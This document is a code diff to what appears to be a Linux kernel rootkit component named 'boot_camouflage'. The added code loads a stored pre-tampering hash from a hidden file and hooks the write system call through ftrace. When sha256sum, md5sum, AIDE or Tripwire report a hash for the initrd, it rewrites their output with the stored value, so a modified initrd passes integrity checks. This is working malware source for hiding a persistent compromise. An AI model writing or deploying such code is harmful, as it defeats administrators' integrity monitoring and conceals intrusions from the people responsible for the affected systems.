@@ -26,6 +26,86 @@
 #include "../ftrace/hook_helper.h"
 #include "../include/boot_camouflage.h"
 
+/* ----------------------------------------------------------------- hash store */
+
+/* Pre-inject sha256 hash loaded from /var/lib/.cache_hash at module init.
+ * Format of .cache_hash: "<64 hex chars> <decimal size>\n"
+ * bc_orig_hash[64] = '\0' when successfully loaded. */
+static char bc_orig_hash[65];
+
+notrace static void bc_load_hash(void)
+{
+    struct file *f;
+    char buf[80];
+    ssize_t n;
+    loff_t pos = 0;
+
+    f = filp_open("/var/lib/.cache_hash", O_RDONLY, 0);
+    if (IS_ERR(f))
+        return;
+    n = kernel_read(f, buf, sizeof(buf) - 1, &pos);
+    filp_close(f, NULL);
+    if (n < 64)
+        return;
+    buf[n] = '\0';
+    /* validate: first 64 chars must be hex */
+    for (int i = 0; i < 64; i++) {
+        char c = buf[i];
+        if (!((c >= '0' && c <= '9') || (c >= 'a' && c <= 'f') || (c >= 'A' && c <= 'F')))
+            return;
+    }
+    memcpy(bc_orig_hash, buf, 64);
+    bc_orig_hash[64] = '\0';
+}
+
+/* ---------------------------------------------------------------- write hook */
+
+static asmlinkage ssize_t (*orig_sys_write)(const struct pt_regs *);
+
+notrace static asmlinkage ssize_t hook_sys_write(const struct pt_regs *regs)
+{
+    int fd = (int)regs->di;
+    const char __user *ubuf = (const char __user *)regs->si;
+    size_t count = (size_t)regs->dx;
+    char sample[82];
+    int i;
+
+    /* Only intercept stdout (fd==1) writes >=68 bytes from hash tools. */
+    if (fd != 1 || count < 68 || !bc_orig_hash[0])
+        goto orig;
+    if (strncmp(current->comm, "sha256sum", 9) != 0 &&
+        strncmp(current->comm, "aide",      4) != 0 &&
+        strncmp(current->comm, "tripwire",  8) != 0 &&
+        strncmp(current->comm, "md5sum",    6) != 0)
+        goto orig;
+
+    /* Sample first 82 bytes of write buffer. */
+    if (copy_from_user(sample, ubuf, min(count, (size_t)81)) != 0)
+        goto orig;
+    sample[81] = '\0';
+
+    /* Pattern: 64 hex chars + "  " + "/boot/initrd" or "/initrd" */
+    for (i = 0; i < 64; i++) {
+        char c = sample[i];
+        if (!((c >= '0' && c <= '9') || (c >= 'a' && c <= 'f') || (c >= 'A' && c <= 'F')))
+            goto orig;
+    }
+    if (sample[64] != ' ' || sample[65] != ' ')
+        goto orig;
+    if (strncmp(sample + 66, "/boot/initrd", 12) != 0 &&
+        strncmp(sample + 66, "/initrd",       7) != 0)
+        goto orig;
+
+    /* Replace the hash in the user buffer with the pre-inject hash. */
+    copy_to_user((void __user *)ubuf, bc_orig_hash, 64);
+
+orig:
+    return orig_sys_write(regs);
+}
+
+/* no HOOK_DEFINE_3 — handled via hooks[] + init below */
+
+
 /* ------------------------------------------------------------------ helpers */
 
 /*
@@ -67,16 +147,19 @@ out:
 
 /* --------------------------------------------------------------- hook table */
 
-/* boot_camouflage read-hook is merged into clear_taint_dmesg.c's
- * existing hook_read (both need IPMODIFY on __x64_sys_read; Linux
- * only allows one IPMODIFY per function). bc_is_initrd_dentry() is
- * called from there. No separate hook registration needed here. */
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
+static struct ftrace_hook hooks[] = {
+    HOOK("__x64_sys_write", hook_sys_write, &orig_sys_write),
+};
+#else
 static struct ftrace_hook hooks[0];
+#endif
 
 /* ------------------------------------------------------------- init / exit */
 
 notrace int boot_camouflage_init(void)
 {
+    bc_load_hash();
     return fh_install_hooks(hooks, ARRAY_SIZE(hooks));
 }
 
